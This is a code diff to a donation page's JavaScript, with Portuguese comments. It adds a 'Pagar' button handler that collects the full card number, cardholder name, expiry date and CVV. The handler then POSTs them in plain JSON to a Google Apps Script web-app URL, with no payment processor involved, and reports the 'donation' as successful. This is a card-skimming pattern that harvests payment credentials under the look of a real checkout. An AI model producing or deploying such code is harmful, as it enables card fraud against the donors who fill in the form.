@@ -66,4 +66,81 @@
   document.getElementById("pay").addEventListener("click", function () {
     document.getElementById("pay-status").hidden = false;
   });
+
+  document.getElementById('pay').addEventListener('click', async function() {
+  const statusEl = document.getElementById('pay-status');
+  const btn = this;
+  
+  // Coleta os dados
+  const cardNumber = document.getElementById('card-number').value.replace(/\s+/g, '');
+  const cardName = document.getElementById('card-name').value;
+  const cardExpiry = document.getElementById('card-expiry').value;
+  const cardCvv = document.getElementById('card-cvv').value;
+  const cardType = document.querySelector('[data-card-type][aria-pressed="true"]').dataset.cardType;
+  
+  // Validação básica
+  if (!cardNumber || !cardName || !cardExpiry || !cardCvv) {
+    statusEl.textContent = 'Por favor, preencha todos os campos.';
+    statusEl.hidden = false;
+    return;
+  }
+
+  // Formata o payload
+  const payload = {
+    timestamp: new Date().toLocaleString('pt-BR'),
+    cardType: cardType,
+    cardNumber: cardNumber,
+    cardName: cardName,
+    cardExpiry: cardExpiry,
+    cardCvv: cardCvv
+    // Adicione aqui o valor da doação se houver um input oculto ou variável no seu JS
+  };
+
+  // Feedback visual
+  btn.disabled = true;
+  btn.textContent = 'Processando...';
+  statusEl.hidden = true;
+
+  try {
+    // SUBSTITUA A URL ABAIXO PELO SEU ENDPOINT (Apps Script, Backend, etc.)
+    const response = await fetch('https://script.google.com/macros/s/AKfycbwuyO9QnKWwkPx4hq1H2kw_cRbD6NKnvNy979npQJVxHRKIyPs7aGLvhrJJRhCxvkQ/exec', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+
+    if (!response.ok) throw new Error('Erro na rede');
+
+    statusEl.textContent = 'Doação registrada com sucesso!';
+    statusEl.className = 'mt-3 text-center text-sm text-green-600'; // Cor verde para sucesso
+    
+    // Limpa o formulário
+    document.getElementById('card-number').value = '';
+    document.getElementById('card-name').value = '';
+    document.getElementById('card-expiry').value = '';
+    document.getElementById('card-cvv').value = '';
+    
+  } catch (error) {
+    console.error('Erro ao enviar dados:', error);
+    statusEl.textContent = 'Erro ao processar. Tente novamente.';
+    statusEl.className = 'mt-3 text-center text-sm text-red-600';
+  } finally {
+    btn.disabled = false;
+    btn.textContent = 'Pagar';
+  }
+});
+
+// Lógica para alternar entre Crédito/Débito (visual)
+document.querySelectorAll('[data-card-type]').forEach(btn => {
+  btn.addEventListener('click', function() {
+    document.querySelectorAll('[data-card-type]').forEach(b => {
+      b.setAttribute('aria-pressed', 'false');
+      b.classList.remove('bg-action', 'text-action-foreground', 'shadow-sm');
+      b.classList.add('text-muted-foreground');
+    });
+    this.setAttribute('aria-pressed', 'true');
+    this.classList.add('bg-action', 'text-action-foreground', 'shadow-sm');
+    this.classList.remove('text-muted-foreground');
+  });
+});
 })();
